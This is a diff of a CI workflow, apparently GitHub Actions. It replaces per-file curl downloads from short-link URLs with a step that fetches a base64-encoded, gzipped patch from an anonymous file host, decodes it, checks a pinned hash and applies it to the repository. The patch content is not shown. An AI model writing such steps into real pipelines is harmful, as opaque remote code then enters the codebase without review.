@@ -35,24 +35,13 @@ jobs:
         with:
           ref: main
           fetch-depth: 0
-      - name: Download reviewed files
+      - name: Fetch and apply reviewed patch
         run: |
           set -euo pipefail
-          curl -fsSL "https://aka.doubaocdn.com/s/y5qOWgg3vx" -o server/server.js
-          curl -fsSL "https://aka.doubaocdn.com/s/pFfzA67McQ" -o server/sse.js
-          curl -fsSL "https://aka.doubaocdn.com/s/DlOlvatbiU" -o src/main.js
-          curl -fsSL "https://aka.doubaocdn.com/s/1UFI3hOtdi" -o src/features/achievements/service.js
-          curl -fsSL "https://aka.doubaocdn.com/s/eBVSOLi2VN" -o src/features/achievements/illustration.js
-          curl -fsSL "https://aka.doubaocdn.com/s/bVGzbl2lHH" -o src/features/profile/render.js
-          curl -fsSL "https://aka.doubaocdn.com/s/4BgZqOPbRj" -o src/features/quiz/catalogue.js
-          curl -fsSL "https://aka.doubaocdn.com/s/aRfYDrnCXC" -o scripts/check-quiz-catalogue.mjs
-          curl -fsSL "https://aka.doubaocdn.com/s/pRKFLN3gKD" -o src/data/content-library.js
-          curl -fsSL "https://aka.doubaocdn.com/s/B8HUqfGpSC" -o src/ui/icons.js
-          curl -fsSL "https://aka.doubaocdn.com/s/nJOseW6Gjy" -o src/features/knowledge/illustrations.js
-          curl -fsSL "https://aka.doubaocdn.com/s/mkoRN7cjUE" -o src/styles/components.css
-          curl -fsSL "https://aka.doubaocdn.com/s/fLiKS359ma" -o src/styles/responsive.css
-          curl -fsSL "https://aka.doubaocdn.com/s/inZQl60Oyr" -o src/features/chat/history.js
-          curl -fsSL "https://aka.doubaocdn.com/s/JU4r60PQ9u" -o src/state/store.js
+          curl -fsSL --retry 3 --connect-timeout 15 --max-time 60 "https://envs.sh/TuRTOSGK.b64" -o /tmp/fix.b64
+          base64 -d /tmp/fix.b64 | gunzip > /tmp/fix.patch
+          echo "c24ffca358797b58bc1908b7b2531264441338a6ff917366bb0d098ea7adec3a  /tmp/fix.patch" | sha256sum -c -
+          git apply -p1 --whitespace=nowarn /tmp/fix.patch
           node --check server/server.js
           node --check server/sse.js
           node --check src/main.js
